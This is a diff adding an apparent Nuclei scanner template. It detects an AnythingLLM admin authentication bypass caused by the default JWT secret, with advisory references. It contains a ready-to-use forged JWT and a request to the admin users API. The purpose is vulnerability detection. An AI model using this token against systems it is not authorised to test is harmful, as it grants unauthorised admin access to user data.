@@ -1,0 +1,59 @@
+id: anythingllm-default-jwt-admin
+
+info:
+  name: AnythingLLM - Admin Authentication Bypass (Default JWT Secret)
+  author: Hebing123
+  severity: critical
+  description: |
+    AnythingLLM publishes the placeholder JWT secret "my-random-string-for-seeding"
+    in server/.env.example and in the official Kubernetes manifest. In multi-user mode
+    the server verifies HS256 tokens with this unchanged secret and loads the user from
+    the id claim without any further credential check. An unauthenticated attacker can
+    therefore forge a token for id 1, the first user created in multi-user mode, and
+    access admin-only APIs such as /api/admin/users.
+  reference:
+    - https://github.com/advisories/GHSA-jq5j-fpc7-wcmf
+    - https://github.com/Hebing123/cve/issues/99
+    - https://github.com/Mintplex-Labs/anything-llm/blob/v1.20.0/server/.env.example#L2
+    - https://github.com/Mintplex-Labs/anything-llm/blob/v1.20.0/cloud-deployments/k8/manifest.yaml#L157-L158
+  classification:
+    cwe-id: CWE-798
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 9.8
+  metadata:
+    max-request: 1
+    vendor: mintplex_labs
+    product: anythingllm
+    verified: true
+  tags: anythingllm,default-jwt,jwt,auth-bypass,admin,misconfig,vuln
+
+variables:
+  token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwiaWF0IjoxNzgwMDAwMDAwfQ.cyGf3dTLTxD9mtPa9otr3ON4PGnXg_OZLdDutneLlrg
+
+http:
+  - raw:
+      - |
+        GET /api/admin/users HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+        Authorization: Bearer {{token}}
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: body
+        words:
+          - '"users":['
+          - '"id":1,'
+          - '"role":"admin"'
+          - '"username":"'
+        condition: and
+
+      - type: word
+        part: header
+        words:
+          - application/json
+
+      - type: status
+        status:
+          - 200
